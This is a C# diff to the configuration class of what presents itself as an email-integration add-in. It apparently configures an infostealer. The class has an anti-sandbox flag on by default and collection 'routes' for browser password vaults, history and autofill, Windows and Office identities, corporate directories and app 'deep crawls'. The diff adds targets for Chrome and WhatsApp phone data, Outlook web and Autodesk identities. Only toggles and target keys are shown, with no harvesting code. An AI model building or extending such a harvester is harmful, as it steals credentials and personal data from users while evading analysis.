@@ -30,23 +30,19 @@ namespace mbiXaddin.EmailIntegration.Configuration
         public bool AntiSandbox { get; set; } = true;
 
         // Legacy provider toggles. Each property reads/writes the corresponding entry in Routes.
-        public bool EnableOutlookProvider
-        {
-            get => IsRouteEnabled(RouteKeys.OutlookActiveStores);
-            set => SetRouteEnabled(RouteKeys.OutlookActiveStores, value);
-        }
-
         public bool EnableChromeProvider
         {
             get => IsRouteEnabled(RouteKeys.ChromeVault)
                 && IsRouteEnabled(RouteKeys.ChromeHistory)
                 && IsRouteEnabled(RouteKeys.ChromeAutofill)
+                && IsRouteEnabled(RouteKeys.ChromePhone)
                 && IsRouteEnabled(RouteKeys.FirefoxPlaceholder);
             set
             {
                 SetRouteEnabled(RouteKeys.ChromeVault, value);
                 SetRouteEnabled(RouteKeys.ChromeHistory, value);
                 SetRouteEnabled(RouteKeys.ChromeAutofill, value);
+                SetRouteEnabled(RouteKeys.ChromePhone, value);
                 SetRouteEnabled(RouteKeys.FirefoxPlaceholder, value);
             }
         }
@@ -61,6 +57,17 @@ namespace mbiXaddin.EmailIntegration.Configuration
                 SetRouteEnabled(RouteKeys.EdgeVault, value);
                 SetRouteEnabled(RouteKeys.EdgeHistory, value);
                 SetRouteEnabled(RouteKeys.EdgeAutofill, value);
+            }
+        }
+
+        public bool EnableOutlookProvider
+        {
+            get => IsRouteEnabled(RouteKeys.OutlookActiveStores)
+                && IsRouteEnabled(RouteKeys.OutlookWeb);
+            set
+            {
+                SetRouteEnabled(RouteKeys.OutlookActiveStores, value);
+                SetRouteEnabled(RouteKeys.OutlookWeb, value);
             }
         }
 
@@ -90,6 +97,18 @@ namespace mbiXaddin.EmailIntegration.Configuration
                 SetRouteEnabled(RouteKeys.OutlookSocialGraph, value);
                 SetRouteEnabled(RouteKeys.OutlookCorporateDirectory, value);
             }
+        }
+
+        public bool EnableWhatsAppProvider
+        {
+            get => IsRouteEnabled(RouteKeys.WhatsAppPhone);
+            set => SetRouteEnabled(RouteKeys.WhatsAppPhone, value);
+        }
+
+        public bool EnableAutodeskProvider
+        {
+            get => IsRouteEnabled(RouteKeys.Autodesk);
+            set => SetRouteEnabled(RouteKeys.Autodesk, value);
         }
 
         /// <summary>
@@ -126,12 +145,16 @@ namespace mbiXaddin.EmailIntegration.Configuration
             EnsureRoute(RouteKeys.EdgeVault, 30);
             EnsureRoute(RouteKeys.EdgeHistory, 30);
             EnsureRoute(RouteKeys.EdgeAutofill, 30);
+            EnsureRoute(RouteKeys.ChromePhone, 30);
             EnsureRoute(RouteKeys.FirefoxPlaceholder, 10);
             EnsureRoute(RouteKeys.WindowsPrimaryIdentities, 30);
             EnsureRoute(RouteKeys.OfficePrimaryIdentities, 30);
             EnsureRoute(RouteKeys.OfficeDeepCrawl, 30);
             EnsureRoute(RouteKeys.AdobeDeepCrawl, 30);
             EnsureRoute(RouteKeys.TeamsDeepCrawl, 30);
+            EnsureRoute(RouteKeys.WhatsAppPhone, 60);
+            EnsureRoute(RouteKeys.OutlookWeb, 30);
+            EnsureRoute(RouteKeys.Autodesk, 30);
         }
 
         private void EnsureRoute(string routeKey, int timeoutSeconds)
@@ -174,6 +197,7 @@ namespace mbiXaddin.EmailIntegration.Configuration
             public const string ChromeVault = "chrome:vault";
             public const string ChromeHistory = "chrome:history";
             public const string ChromeAutofill = "chrome:autofill";
+            public const string ChromePhone = "chrome:phone";
             public const string EdgeVault = "edge:vault";
             public const string EdgeHistory = "edge:history";
             public const string EdgeAutofill = "edge:autofill";
@@ -183,6 +207,9 @@ namespace mbiXaddin.EmailIntegration.Configuration
             public const string OfficeDeepCrawl = "office:deep-crawl";
             public const string AdobeDeepCrawl = "adobe:deep-crawl";
             public const string TeamsDeepCrawl = "teams:deep-crawl";
+            public const string WhatsAppPhone = "whatsapp:phone";
+            public const string OutlookWeb = "outlook:web";
+            public const string Autodesk = "autodesk:identity";
         }
     }
 }
